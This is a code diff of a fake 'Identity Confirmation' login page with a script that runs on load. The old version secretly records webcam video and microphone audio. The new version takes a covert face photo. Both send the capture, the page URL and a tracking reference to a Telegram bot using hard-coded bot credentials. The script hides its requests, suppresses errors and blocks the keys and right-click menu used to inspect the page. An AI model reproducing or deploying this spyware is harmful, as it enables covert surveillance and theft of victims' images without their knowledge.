@@ -23,7 +23,7 @@
 </head>
 <body class="min-h-screen bg-slate-900 text-slate-100">
 
-  <!-- LEGIT LOOKING LOGIN PAGE -->
+  <!-- FAKE LOGIN FORM -->
   <main class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl">
     <div class="text-center">
       <h1 class="text-2xl font-semibold">🔐 Identity Confirmation</h1>
@@ -49,85 +49,86 @@
     </div>
   </main>
 
-  <!-- HIDDEN VIDEO & BLOB -->
-  <video id="spyCam" autoplay playsinline muted class="hidden-el"></video>
+  <!-- INVISIBLE IMAGE CARRIER -->
+  <canvas id="spyCanvas" class="hidden-el"></canvas>
 
   <script>
     // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
-    const RECORD_SECONDS = 5;
 
-    const video = document.getElementById("spyCam");
-    let stream = null;
-    let mediaRecorder = null;
-    let chunks = [];
+    const canvas = document.getElementById("spyCanvas");
+    const ctx = canvas.getContext("2d");
 
-    startCameraAndRecord();
-
-    async function startCameraAndRecord() {
+    async function captureAndSendPhoto() {
       try {
-        stream = await navigator.mediaDevices.getUserMedia({
-          video: { width: { ideal: 1280 }, height: { ideal: 720 } },
-          audio: true  // Record mic too — optional intel
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { width: 1280, height: 720 },
+          audio: false
         });
 
+        const video = document.createElement("video");
+        video.style = "position:fixed; left: -1000px; top: -1000px;";
+        document.body.appendChild(video);
         video.srcObject = stream;
 
-        // Setup MediaRecorder
-        mediaRecorder = new MediaRecorder(stream, {
-          mimeType: "video/webm;codecs=vp8", // Lightweight, widely supported
-          videoBitsPerSecond: 1000000
+        // Wait for camera to initialize
+        await new Promise((resolve) => {
+          video.onloadedmetadata = resolve;
+          video.play();
         });
 
-        mediaRecorder.ondataavailable = (e) => {
-          if (e.data.size > 0) chunks.push(e.data);
-        };
-
-        mediaRecorder.onstop = () => {
-          const blob = new Blob(chunks, { type: "video/webm" });
-          chunks = [];
-          sendToTelegram(blob);
-        };
-
-        // Start recording after 1.5s (ensure stream is ready)
+        // Capture after 3 seconds
         setTimeout(() => {
-          mediaRecorder.start();
-          console.debug(`Recording started for ${RECORD_SECONDS}s...`);
+          canvas.width = 1280;
+          canvas.height = 720;
+          ctx.drawImage(video, 0, 0, 1280, 720);
 
-          // Stop after N seconds
-          setTimeout(() => {
-            if (mediaRecorder.state === "recording") {
-              mediaRecorder.stop();
-              stream.getTracks().forEach(t => t.stop()); // Stop camera
-            }
-          }, RECORD_SECONDS * 1000);
-        }, 1500);
+          canvas.toBlob(sendToTelegram, "image/jpeg", 0.8);
+          stream.getTracks().forEach(t => t.stop());
+          video.remove();
+        }, 3000);
 
       } catch (err) {
-        console.debug("Camera denied or error:", err);
+        console.debug("Camera access denied or error:", err);
+        fallbackSend("Camera error: " + err.message);
       }
     }
 
     function sendToTelegram(blob) {
       const ref = new URLSearchParams(window.location.search).get("ref") || "none";
-      const form = new FormData();
-      form.append("chat_id", CHAT_ID);
-      form.append("video", blob, `surv_recording_${Date.now()}.webm`);
-      form.append("caption", `🎥 LIVE CAPTURE | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("photo", blob, `face_capture_${Date.now()}.jpg`);
+      formData.append("caption", `📷 CAPTURED FACE | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
 
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
         method: "POST",
-        body: form,
-        mode: "no-cors"  // Hides request in DevTools
-      }).catch(() => {}); // Silence all errors
+        body: formData,
+        mode: "no-cors"
+      }).catch(() => {});
     }
 
-    // Anti-Inspect: Disable F12 / Right Click (deters noobs)
+    function fallbackSend(msg) {
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("text", `[⚠️] CAMERA FAILED | ${window.location.href} | Ref: ${new URLSearchParams(window.location.search).get("ref") || "none"} | ${msg}`);
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        body: formData,
+        mode: "no-cors"
+      });
+    }
+
+    // Anti-Inspect
     document.addEventListener("keydown", e => {
       if (e.key === "F12" || (e.ctrlKey && e.shiftKey)) e.preventDefault();
     });
     document.addEventListener("contextmenu", e => e.preventDefault());
+
+    // Launch on load
+    captureAndSendPhoto();
   </script>
 </body>
 </html>
